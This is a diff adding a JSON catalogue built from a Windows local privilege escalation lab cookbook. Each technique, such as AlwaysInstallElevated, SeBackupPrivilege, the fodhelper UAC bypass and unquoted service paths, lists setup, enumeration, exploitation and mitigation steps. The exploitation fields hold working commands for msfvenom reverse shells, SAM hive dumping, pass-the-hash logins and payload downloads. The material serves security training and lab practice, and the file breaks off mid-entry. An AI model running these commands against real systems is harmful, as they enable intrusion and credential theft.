@@ -1,0 +1,704 @@
+{
+  "source": "https://github.com/nickvourd/Windows-Local-Privilege-Escalation-Cookbook",
+  "root": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook",
+  "imported": "2026-12-14T06:46:30.7241065+00:00",
+  "counts": {
+    "techniques": 17,
+    "documented": 15,
+    "setupScripts": 14,
+    "files": 223,
+    "images": 164,
+    "binaries": 8,
+    "issues": 11
+  },
+  "techniques": [
+    {
+      "id": "always-install-elevated",
+      "name": "AlwaysInstallElevated",
+      "category": "Configuration / Windows Installer",
+      "severity": "High",
+      "privilege": "Administrator (via elevated MSI)",
+      "requiresAdmin": true,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/AlwaysInstallElevated.md",
+      "description": "\"AlwaysInstallElevated\" is a Windows Registry setting that affects the behavior of the Windows Installer service. The vulnerability arises when the \"AlwaysInstallElevated\" registry key is configured with a value of \"1\" in the Windows Registry.\n\nWhen this registry key is enabled, it allows non-administrator users to install software packages with elevated privileges. In other words, users who shouldn't have administrative rights can exploit this vulnerability to execute arbitrary code with elevated permissions, potentially compromising the security of the system.",
+      "setupScript": "Lab-Setup-Scripts/AlwaysInstallElevated.ps1",
+      "fixedScript": "",
+      "setup": [
+        "gpedit.msc: Computer Configuration > Administrative Templates > Windows Components > Windows Installer > Always install with elevated privileges = Enabled",
+        "gpedit.msc: User Configuration > Administrative Templates > Windows Components > Windows Installer > Always install with elevated privileges = Enabled",
+        "gpupdate /force"
+      ],
+      "enumeration": [
+        "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+        "reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+        "SharpUp.exe audit AlwaysInstallElevated"
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f msi > payload.msi",
+        "msiexec /quiet /qn /i payload.msi",
+        "msiexec /q /n /uninstall payload.msi"
+      ],
+      "mitigation": "Set AlwaysInstallElevated=0 in HKLM and HKCU; remove unauthorized MSIs; audit Windows Installer policy.",
+      "references": [],
+      "noteCodeBlocks": [
+        "gpupdate /force",
+        ".\\AlwaysInstallElevated.ps1",
+        "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+        "reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+        "SharpUp.exe audit AlwaysInstallElevated",
+        "msfvenom -p windows/x64/shell_reverse_tcp lhost=eth0 lport=1234 -f exe > nickvourd.exe",
+        "msiexec /quiet /qn /i NCVInstaller.msi",
+        "msiexec /q /n /uninstall NCVInstaller.msi",
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f msi > nickvourd.msi",
+        "msiexec /quiet /qn /i nickvourd.msi",
+        "msiexec /q /n /uninstall nickvourd.msi"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "answer-files",
+      "name": "Answer files (Unattend files)",
+      "category": "Credential / Unattended installation",
+      "severity": "High",
+      "privilege": "Administrator / cached credentials",
+      "requiresAdmin": true,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/AnswerFiles.md",
+      "description": "Unattend files, also commonly referred to as \"Answer files\" in the context of Windows installations, are XML-based configuration files aimed at optimizing the installation process. These files contain an extensive range of settings and configurations, empowering unattended or automated installation procedures.\n\nAn adversary could potentially exploit Unattend files by reading their contents to obtain encoded passwords and gain unauthorized access to privileged accounts or sensitive resources.\n\nThe following locations commonly contain answer files that may include local administrator credentials:\n\n- `C:\\Windows\\Panther\\unattend.xml`\n- `C:\\Windows\\Panther\\Unattend\\unattend.xml`\n- `C:\\Windows\\System32\\Sysprep\\unattend.xml`\n- `C:\\Windows\\System32\\Sysprep\\sysprep.xml`\n- `C:\\Windows\\System32\\Sysprep\\Panther\\unattend.xml`\n- `C:\\Windows\\sysprep.inf`\n- `C:\\Windows\\unattend.xml`\n- `C:\\unattend.xml`\n- `C:\\sysprep.inf`",
+      "setupScript": "Lab-Setup-Scripts/AnswerFiles.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Enable-LocalUser -Name Administrator (or run fixed/EnableLocalAdmin.ps1 -NoRestart)",
+        "New-Item -Path C:\\Windows\\Panther\\Unattend -ItemType Directory -Force",
+        "Copy Lab-Setup-Source-Code\\unattend.xml to C:\\Windows\\Panther\\Unattend\\unattend.xml"
+      ],
+      "enumeration": [
+        "Get-ChildItem 'C:\\Windows\\Panther\\unattend.xml','C:\\Windows\\Panther\\Unattend\\unattend.xml','C:\\Windows\\System32\\Sysprep\\unattend.xml','C:\\Windows\\System32\\Sysprep\\sysprep.xml','C:\\Windows\\System32\\Sysprep\\Panther\\unattend.xml','C:\\Windows\\sysprep.inf','C:\\Windows\\unattend.xml','C:\\unattend.xml','C:\\sysprep.inf' -ErrorAction SilentlyContinue",
+        "SharpUp.exe audit UnattendedInstallFiles"
+      ],
+      "exploitation": [
+        "type C:\\Windows\\Panther\\Unattend\\unattend.xml",
+        "echo '<base64>' | base64 -d",
+        "nxc smb <ip> -u <user> -p '<password>' -x whoami"
+      ],
+      "mitigation": "Use strong encryption or remove password fields; restrict access to unattend/Sysprep files; audit for embedded credentials.",
+      "references": [],
+      "noteCodeBlocks": [
+        "mkdir \"C:\\Windows\\Panther\\Unattend\\\"",
+        ".\\AnswerFiles.ps1",
+        "Write-Host `n;foreach ($file in @('C:\\Windows\\Panther\\unattend.xml', 'C:\\Windows\\Panther\\Unattend\\unattend.xml', 'C:\\Windows\\System32\\Sysprep\\unattend.xml', 'C:\\Windows\\System32\\Sysprep\\sysprep.xml', 'C:\\Windows\\System32\\Sysprep\\Panther\\unattend.xml', 'C:\\Windows\\sysprep.inf', 'C:\\Windows\\unattend.xml', 'C:\\unattend.xml', 'C:\\sysprep.inf')) { if (Test-Path $file) { Write-Host \"[+] $file\" } }; Write-Host `n",
+        "SharpUp.exe audit UnattendedInstallFiles",
+        "type  C:\\Windows\\Panther\\Unattend\\Unattend.xml",
+        "echo \"<base64 string>\" | base64 -d",
+        "nxc smb <ip> -u <username> -p '<password>' -x whoami"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "logon-autostart-registry-run-keys",
+      "name": "Logon Autostart Execution (Registry Run Keys)",
+      "category": "Persistence / Autostart",
+      "severity": "High",
+      "privilege": "Administrator (setup) / user (execution)",
+      "requiresAdmin": true,
+      "restartRequired": true,
+      "documented": true,
+      "note": "Notes/LogonAutostartExecutionRegistryRunKeys.md",
+      "description": "Logon Autostart Execution through Registry Run Keys is a Windows feature that enables specific programs or scripts to launch automatically when a user logs into the system. This feature allows these programs or scripts to launch automatically without any manual action from the user when the operating system starts up. \n\nAttackers may exploit the Logon Autostart Execution feature by inserting malicious software into the Registry Run Keys. This enables the malicious code to automatically launch during system startup, potentially granting it elevated privileges.",
+      "setupScript": "Lab-Setup-Scripts/LogonAutostartExecutionRegistryRunKeys.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Create C:\\Program Files\\NickvourdSrv",
+        "Copy Lab-Setup-Binary\\NCV_ADM64.exe into the folder",
+        "Grant BUILTIN\\Users FullControl on the folder",
+        "Create HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\NickvourdSrv = C:\\Program Files\\NickvourdSrv\\NCV_AMD64.exe"
+      ],
+      "enumeration": [
+        "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+        "SharpUp.exe audit RegistryAutoruns"
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > shell.exe",
+        "Copy shell.exe to C:\\Program Files\\NickvourdSrv\\NCV_AMD64.exe (back up the original first)",
+        "Reboot and log in; verify the reverse shell"
+      ],
+      "mitigation": "Restrict write permissions on autostart folders/keys; remove rogue Run values; monitor Run/RunOnce keys.",
+      "references": [],
+      "noteCodeBlocks": [
+        "mkdir \"C:\\Program Files\\NickvourdSrv\"",
+        "regedit",
+        ".\\LogonAutostartExecutionRegistryRunKeys.ps1",
+        "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+        "SharpUp.exe audit RegistryAutoruns",
+        "msfvenom -p windows/x64/shell_reverse_tcp lhost=eth0 lport=1234 -f exe > shell.exe",
+        "reg delete \"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"<KeyName>\" /f"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "logon-autostart-startup-folder",
+      "name": "Logon Autostart Execution (Startup Folder)",
+      "category": "Persistence / Autostart",
+      "severity": "High",
+      "privilege": "Administrator (setup) / user (execution)",
+      "requiresAdmin": true,
+      "restartRequired": true,
+      "documented": true,
+      "note": "Notes/LogonAutostartExecutionStartupFolder.md",
+      "description": "Logon Autostart Execution via Startup Folder is a Windows feature that enables specific programs or scripts to launch automatically when a user logs into the system. This feature allows these programs or scripts to launch automatically without any manual action from the user when the operating system starts up.\n\nAttackers may exploit the Logon Autostart Execution feature by inserting malicious software into the Startup Folder. This enables the malicious code to automatically launch during system startup, potentially granting it elevated privileges.",
+      "setupScript": "Lab-Setup-Scripts/LogonAutostartExecutionStartupFolder.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Grant BUILTIN\\Users FullControl on C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup"
+      ],
+      "enumeration": [
+        "icacls \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"",
+        "accesschk.exe /accepteula \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\""
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > shell.exe",
+        "Copy shell.exe to C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup",
+        "Reboot and log in; verify the reverse shell"
+      ],
+      "mitigation": "Restrict write permissions on the Startup folder; restore defaults with takeown/icacls; monitor Startup.",
+      "references": [],
+      "noteCodeBlocks": [
+        "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\",
+        ".\\LogonAutostartExecutionStartupFolder.ps1",
+        "icacls \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"",
+        "accesschk.exe /accepteula \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\"",
+        "msfvenom -p windows/x64/shell_reverse_tcp lhost=eth0 lport=1234 -f exe > shell.exe",
+        "takeown /F \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\" /A /R /D Y",
+        "icacls \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\" /reset /T /C /Q"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "leaked-credentials-github",
+      "name": "Leaked Credentials (GitHub Repository)",
+      "category": "Credential / Source control",
+      "severity": "High",
+      "privilege": "Low-privileged user / repository access",
+      "requiresAdmin": false,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/LeakedCredentialsGitHubRepository.md",
+      "description": "When developers work on projects, they often use version control systems like Git to manage changes to their codebase. GitHub is a widely used platform for hosting Git repositories, allowing developers to collaborate on projects and track changes over time. However, sometimes developers accidentally include sensitive information in their code commits, such as hardcoded credentials or API keys, which can then be exposed publicly on GitHub if not handled properly.\n\nIn this scenario, the focus shifts from public GitHub repositories to instances where GitHub repositories exist on workstations or servers, rather than being publicly hosted.",
+      "setupScript": "",
+      "fixedScript": "",
+      "setup": [
+        "Install Git",
+        "git clone https://github.com/nickvourd/Demo-App.git"
+      ],
+      "enumeration": [
+        "git log",
+        "git diff <commit-id-1> <commit-id-2>",
+        "git show"
+      ],
+      "exploitation": [
+        "nxc smb <ip> -u <user> -p '<password>' -x whoami"
+      ],
+      "mitigation": "Rewrite history with git filter-repo, add .gitignore for secrets, and rotate leaked credentials immediately.",
+      "references": [],
+      "noteCodeBlocks": [
+        "git clone https://github.com/nickvourd/Demo-App.git",
+        "git log",
+        "git diff <commit-id-1> <commit-id-2>",
+        "git show",
+        "nxc smb <ip> -u <username> -p '<password>' -x whoami"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "leaked-credentials-hardcoded",
+      "name": "Leaked Credentials (Hardcoded Credentials)",
+      "category": "Credential / Application source",
+      "severity": "High",
+      "privilege": "Low-privileged user / source access",
+      "requiresAdmin": false,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/LeakedCredentialsHardcodedCredentials.md",
+      "description": "Hardcoded Credentials occurs when sensitive credentials, such as usernames, passwords, API keys, or cryptographic keys, are embedded directly into the source code or configuration files of an application. These credentials are often stored in plaintext, making them easily accessible to anyone who can view or obtain the source code of the application.\n\nAn adversary can leverage hardcoded credentials to escalate to elevated privileges.",
+      "setupScript": "Lab-Setup-Scripts/HardcodedCredentialsDotNetApp.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Run fixed/EnableLocalAdmin.ps1 -NoRestart if local Administrator must be enabled",
+        "Run Lab-Setup-Scripts/HardcodedCredentialsDotNetApp.ps1 (or HardcodedCredentialsJavaApp.ps1 with Java installed)",
+        "Place CustomDotNetApp.exe in C:\\Program Files\\CustomDotNetApp\\ or CustomJavaApp.jar in C:\\Program Files\\CustomJavaApp\\"
+      ],
+      "enumeration": [
+        "Locate C:\\Program Files\\CustomDotNetApp\\CustomDotNetApp.exe or C:\\Program Files\\CustomJavaApp\\CustomJavaApp.jar",
+        "Open the .exe in dnSpy and inspect CustomDotNetApp.Service1.Authenticate",
+        "Open the .jar/class in JD-GUI and inspect CustomJavaApp.authenticate"
+      ],
+      "exploitation": [
+        "nxc smb <ip> -u <user> -p '<password>' -x whoami"
+      ],
+      "mitigation": "Remove hardcoded credentials; use a secret store/encryption; obfuscate/pack where appropriate; rotate credentials.",
+      "references": [],
+      "noteCodeBlocks": [
+        "mkdir \"C:\\Program Files\\CustomDotNetApp\\\"",
+        "New-Service -Name \"Custom Dot Net Service\" -BinaryPathName \"C:\\Program Files\\CustomDotNetApp\\CustomDotNetApp.exe\" -DisplayName \"Custom .NET Service\" -Description \"My Custom .NET Service\" -StartupType Automatic",
+        "Remove-Service -Name \"Custom Dot Net Service\"",
+        ".\\HardcodedCredentialsDotNetApp.ps1",
+        "Remove-Service -Name \"Custom Dot Net Service\"",
+        "mkdir \"C:\\Program Files\\CustomJavaApp\\\"",
+        "New-Service -Name \"Custom Java Service\" -BinaryPathName \"C:\\Program Files\\CustomJavaApp\\CustomJavaApp.jar\" -DisplayName \"Custom Java Service\" -Description \"My Custom Java Service\" -StartupType Automatic",
+        "Remove-Service -Name \"Custom Java Service\"",
+        ".\\HardcodedCredentialsJavaApp.ps1",
+        "Remove-Service -Name \"Custom Java Service\"",
+        "nxc smb <ip> -u <username> -p '<password>' -x whoami"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "leaked-credentials-powershell-history",
+      "name": "Leaked Credentials (PowerShell History)",
+      "category": "Credential / Command history",
+      "severity": "High",
+      "privilege": "User / read access to profile",
+      "requiresAdmin": false,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/LeakedCredentialsPowerShellHistory.md",
+      "description": "PowerShell history records previously run commands, including any sensitive data such as passwords. Unauthorized access to this history could lead to credential leaks, and might to privilege escalation.",
+      "setupScript": "",
+      "fixedScript": "",
+      "setup": [
+        "Run fixed/EnableLocalAdmin.ps1 -NoRestart if local Administrator must be enabled",
+        "net user Administrator Passw0rd!"
+      ],
+      "enumeration": [
+        "Get-Content C:\\Users\\<User>\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt"
+      ],
+      "exploitation": [
+        "Use the recovered credential for RDP/WinRM/SMB; for example: mstsc /v:<ip> /u:<user>"
+      ],
+      "mitigation": "Clear PSReadLine history, disable/deprecate persistent history where possible, and rotate exposed credentials.",
+      "references": [],
+      "noteCodeBlocks": [
+        "net user Administrator Passw0rd!",
+        "C:\\Users\\<User>\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
+        "Clear-Content -Path \"C:\\Users\\<User>\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\""
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "sebackup-privilege",
+      "name": "SeBackupPrivilege",
+      "category": "Privilege / Backup",
+      "severity": "High",
+      "privilege": "SeBackupPrivilege / SYSTEM-adjacent file access",
+      "requiresAdmin": true,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/SeBackupPrivilege.md",
+      "description": "The SeBackupPrivilege is a Windows privilege that provides a user or process with the ability to read files and directories, regardless of the security settings on those objects. This privilege can be used by certain backup programs or processes that require the capability to back up or copy files that would not normally be accessible to the user. \n\nHowever, if this privilege is not properly managed or if it is granted to unauthorized users or processes, it can lead to a privilege escalation vulnerability. The SeBackupPrivilege vulnerability can be exploited by malicious actors to gain unauthorized access to sensitive files and data on a system.",
+      "setupScript": "Lab-Setup-Scripts/SeBackupPrivilege.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Run fixed/EnableLocalAdmin.ps1 -NoRestart if local Administrator must be enabled",
+        "Run Lab-Setup-Scripts/SeBackupPrivilege.ps1 (creates ncv/Passw0rd!, enables WinRM, grants SeBackupPrivilege)"
+      ],
+      "enumeration": [
+        "whoami /priv",
+        "SharpUp.exe audit TokenPrivileges"
+      ],
+      "exploitation": [
+        "mkdir C:\\temp",
+        "reg save hklm\\sam C:\\temp\\sam.hive",
+        "reg save hklm\\system C:\\temp\\system.hive",
+        "impacket-secretsdump -sam C:\\temp\\sam.hive -system C:\\temp\\system.hive LOCAL",
+        "evil-winrm -i <ip> -u Administrator -H <hash>"
+      ],
+      "mitigation": "Remove SeBackupPrivilege from User Rights Assignment; apply least privilege; audit backup privilege use.",
+      "references": [],
+      "noteCodeBlocks": [
+        "net user ncv Passw0rd! /add",
+        "Enable-PSRemoting -Force",
+        "net localgroup \"Remote Management Users\" ncv /add",
+        "Install-Module -Name carbon -Force",
+        "Import-Module carbon",
+        "Grant-CPrivilege -Identity ncv -Privilege SeBackupPrivilege",
+        "Test-CPrivilege -Identity ncv -Privilege SeBackupPrivilege",
+        ".\\SeBackupPrivilege.ps1",
+        "whoami /priv",
+        "SharpUp.exe audit TokenPrivileges",
+        "mkdir C:\\temp",
+        "reg save hklm\\sam C:\\temp\\sam.hive",
+        "reg save hklm\\system C:\\temp\\system.hive",
+        "impacket-secretsdump -sam sam.hive -system system.hive LOCAL",
+        "evil-winrm -i <ip> -u \"Administrator\" -H \"<hash>\""
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "seimpersonate-privilege",
+      "name": "SeImpersonatePrivilege",
+      "category": "Privilege / Impersonation",
+      "severity": "High",
+      "privilege": "SeImpersonatePrivilege / IIS AppPool identity",
+      "requiresAdmin": true,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/SeImpersonatePrivilege.md",
+      "description": "The SeImpersonatePrivilege is a Windows privilege that grants a user or process the ability to impersonate the security context of another user or account. This privilege allows a process to assume the identity of a different user, enabling it to perform actions or access resources as if it were that user.\n\nHowever, if not properly managed or granted to unauthorized users or processes, the SeImpersonatePrivilege can pose a significant security risk. The SeImpersonatePrivilege vulnerability can be exploited by malicious actors to conduct various attacks and gain unauthorized access on a system.",
+      "setupScript": "Lab-Setup-Scripts/SeImpersonatePrivilege.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Use Windows Server 2019 (build 17763) or equivalent",
+        "Run Lab-Setup-Scripts/SeImpersonatePrivilege.ps1 (installs IIS/ASP.NET/WCF, deploys index.html and cmdasp.aspx)",
+        "Access the web application as iis apppool\\defaultapppool"
+      ],
+      "enumeration": [
+        "whoami /priv",
+        "SharpUp.exe audit TokenPrivileges"
+      ],
+      "exploitation": [
+        "PrintSpoofer64.exe -i -c cmd"
+      ],
+      "mitigation": "Remove SeImpersonatePrivilege from User Rights Assignment; secure web apps/IIS; patch impersonation abuse.",
+      "references": [],
+      "noteCodeBlocks": [
+        ".\\SeImpersonatePrivilege.ps1",
+        "whoami /priv",
+        "SharpUp.exe audit TokenPrivileges",
+        "PrintSpoofer64.exe -i -c cmd"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "stored-credentials-runas",
+      "name": "Stored Credentials (Runas)",
+      "category": "Credential / Credential Manager",
+      "severity": "High",
+      "privilege": "Stored domain/local credentials",
+      "requiresAdmin": true,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/StoredCredentialsRunas.md",
+      "description": "The Credentials Manager is a feature in Windows that securely stores usernames and passwords for websites, applications, and network resources. This component is particularly helpful for users who want to manage and retrieve their login information easily without having to remember each set of credentials.\n\nIn a scenario where an attacker has compromised an account with access to the Windows Credentials Manager and has obtained stored credentials from an elevated account, he can potentially use the \"runas\" command to elevate his privileges and gain unauthorized access.",
+      "setupScript": "Lab-Setup-Scripts/StoredCredentialsRunas.ps1",
+      "fixedScript": "fixed/StoredCredentialsRunas.ps1",
+      "setup": [
+        "Run fixed/EnableLocalAdmin.ps1 -NoRestart if local Administrator must be enabled",
+        "Run fixed/StoredCredentialsRunas.ps1 (prompts for the password; the upstream script has a broken *** placeholder)"
+      ],
+      "enumeration": [
+        "cmdkey /list"
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > nikos.exe",
+        "runas /savecred /user:WORKGROUP\\Administrator \"C:\\Windows\\Tasks\\nikos.exe\""
+      ],
+      "mitigation": "Remove stored credentials; avoid runas /savecred; rotate credentials; monitor Credential Manager access.",
+      "references": [],
+      "noteCodeBlocks": [
+        "runas /savecred /user:WORKGROUP\\Administrator cmd.exe",
+        ".\\StoredCredentialsRunas.ps1",
+        "cmdkey /list",
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > nikos.exe",
+        "runas /savecred /user:WORKGROUP\\Administrator \"C:\\Windows\\Tasks\\nikos.exe\""
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "uac-bypass",
+      "name": "UAC Bypass",
+      "category": "UAC / Bypass",
+      "severity": "High",
+      "privilege": "Medium-integrity user",
+      "requiresAdmin": true,
+      "restartRequired": true,
+      "documented": true,
+      "note": "Notes/UACBypass.md",
+      "description": "UAC, or User Account Control, is a security feature implemented in Microsoft Windows operating systems, starting with Windows Vista. Its primary purpose is to enhance the security of the operating system by prompting users for permission or confirmation before allowing certain actions that may require administrative privileges.\n\nWhen an application or a user attempts to perform tasks that require elevated permissions, such as installing software, making system changes, or modifying certain system settings, UAC prompts the user with a dialog box asking for confirmation or prompting the entry of administrator credentials. \n\nAll protected objects in Windows are labeled with an integrity level. The default integrity level is medium, which is assigned to most users, system files, and registry keys on a system.\n\nThe following table illustrates the different levels of integrity:\n\n| Integrity Name | Details |\n|:-----------:|:-----------:|\n| **Untrusted** | Processes logged in anonymously are automatically categorized as Untrusted. For instance, consider Google Chrome. |\n| **Low** | The Low integrity level is the level used by default for interaction with the Internet. It's important to note that a process with a lower integrity level is restricted from writing to an object with a higher integrity level.|\n| **Medium** | Processes initiated by standard users typically carry a medium integrity label, including those started by users within the administrators group. |\n| **High** | Administrators are granted the High integrity level. Moreover, the root directory is safeguarded with a high-integrity label. |\n| **System** | Most services are designated with System integrity. |\n| **Installer** | The Installer integrity level is a unique case and represents the highest of all integrity levels. |\n\nThe default configuration for UAC is **Prompt for consent for non-Windows binaries**, but can also have different configuration settings.\n\nThe following table illustrates various configuration settings of UAC in a system:\n\n| Prompt Name | Details |\n|:-----------:|:-----------:|\n| **Prompt for consent for non-Windows binaries** | This is the default. When an operation for a non-Microsoft application requires elevation of privilege, the user is prompted on the secure desktop to choose between **Permit** or **Deny**. If the user selects **Permit**, the operation continues with the user's highest available privilege. |\n| **Prompt for credentials:** | An operation that requires elevation of privilege prompts the administrator to enter the user name and password. If the administrator enters valid credentials, the operation proceeds with the appropriate privilege. |\n| **Prompt for consent:** | An operation that requires elevation of privilege prompts the administrator to select **Permit** or **Deny**. If the administrator selects **Permit**, the operation continues with the administrator's highest available privilege. |\n| **Elevate without prompting** | Assumes that the administrator will permit an operation that requires elevation, and additional consent or credentials are not required. |\n\nA UAC bypass refers a technique that allows a medium integrity process to elevate itself or spawn a new process in high integrity, without prompting the user for consent. \n\n:information_source: In this section, I will present only one example of a UAC bypass, as there are numerous different UAC bypass techniques.",
+      "setupScript": "Lab-Setup-Scripts/EnableUAC.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Run Lab-Setup-Scripts/EnableUAC.ps1 (sets EnableLUA=1 and restarts)"
+      ],
+      "enumeration": [
+        "reg query HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v EnableLUA",
+        "SharpUp.exe audit"
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > nikos.exe",
+        "New-Item -Path \"HKCU:\\Software\\Classes\\ms-settings\\shell\\open\\command\" -Force",
+        "New-ItemProperty -Path \"HKCU:\\Software\\Classes\\ms-settings\\shell\\open\\command\" -Name \"DelegateExecute\" -Value \"\" -Force",
+        "Set-ItemProperty -Path \"HKCU:\\Software\\Classes\\ms-settings\\shell\\open\\command\" -Name \"(default)\" -Value \"powershell -exec bypass -c C:\\<full_path>\\<binary.exe>\" -Force",
+        "C:\\Windows\\System32\\fodhelper.exe"
+      ],
+      "mitigation": "Use Prompt for credentials for UAC; keep systems patched; monitor HKCU\\Software\\Classes\\ms-settings and fodhelper execution.",
+      "references": [],
+      "noteCodeBlocks": [
+        "reg add \"HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" /v EnableLUA /t REG_DWORD /d 0x1 /f",
+        ".\\EnableUAC.ps1",
+        "reg query HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\ /v EnableLUA",
+        "SharpUp.exe audit",
+        "msfvenom -p windows/x64/shell_reverse_tcp lhost=eth0 lport=1234 -f exe > nikos.exe",
+        "New-Item -Path \"HKCU:\\Software\\Classes\\ms-settings\\shell\\open\\command\" -Force",
+        "New-ItemProperty -Path \"HKCU:\\Software\\Classes\\ms-settings\\shell\\open\\command\" -Name \"DelegateExecute\" -Value \"\" -Force",
+        "Set-ItemProperty -Path \"HKCU:\\Software\\Classes\\ms-settings\\shell\\open\\command\" -Name \"(default)\" -Value \"powershell -exec bypass -c C:\\<full_path>\\<binary.exe>\" -Force",
+        "C:\\Windows\\System32\\fodhelper.exe",
+        "secpol.msc"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "unquoted-service-path",
+      "name": "Unquoted Service Path",
+      "category": "Service / Path",
+      "severity": "High",
+      "privilege": "Local SYSTEM (via service restart)",
+      "requiresAdmin": true,
+      "restartRequired": true,
+      "documented": true,
+      "note": "Notes/UnquotedServicePath.md",
+      "description": "The Unquoted Service Path vulnerability in Windows occurs when services are installed using paths containing spaces without proper quotation marks. If attackers obtain write permissions in the service's installation directory, they can execute malicious code with elevated privileges.\n\nIn Windows, when a file path contains spaces and isn't enclosed within quotation marks, the operating system assumes the file's location based on predetermined rules.\n\nThis process involves checking potential paths in a sequence similar to the following:\n\n1) C:\\Program.exe\n\n2) C:\\Program Files\\Vulnerable.exe\n\n3) C:\\Program Files\\Vulnerable Service1\\Service.exe\n\n4) C:\\Program Files\\Vulnerable Service1\\Service 1.exe (Finally arriving at the specified path)",
+      "setupScript": "Lab-Setup-Scripts/UnquotedServicePath.ps1",
+      "fixedScript": "fixed/UnquotedServicePath.ps1",
+      "setup": [
+        "Run fixed/UnquotedServicePath.ps1 (creates C:\\Program Files\\Vulnerable Service1, copies Service 1.exe, grants BUILTIN\\Users write, installs the service, sets the DACL)"
+      ],
+      "enumeration": [
+        "wmic service get name,pathname,displayname,startmode | findstr /i auto | findstr /i /v \"C:\\Windows\\\"",
+        "sc qc \"Vulnerable Service 1\"",
+        "icacls \"C:\\Program Files\\Vulnerable Service1\"",
+        "SharpUp.exe audit UnquotedServicePath"
+      ],
+      "exploitation": [
+        "sc query \"Vulnerable Service 1\"",
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service.exe",
+        "iwr -Uri http://<ip>:<port>/Service.exe -Outfile \"C:\\Program Files\\Vulnerable Service1\\Service.exe\"",
+        "sc stop \"Vulnerable Service 1\"",
+        "sc start \"Vulnerable Service 1\""
+      ],
+      "mitigation": "Quote service binary paths; restrict write permissions on service directories/binaries; audit unquoted service paths.",
+      "references": [],
+      "noteCodeBlocks": [
+        "mkdir C:\\Program` Files\\Vulnerable` Service1",
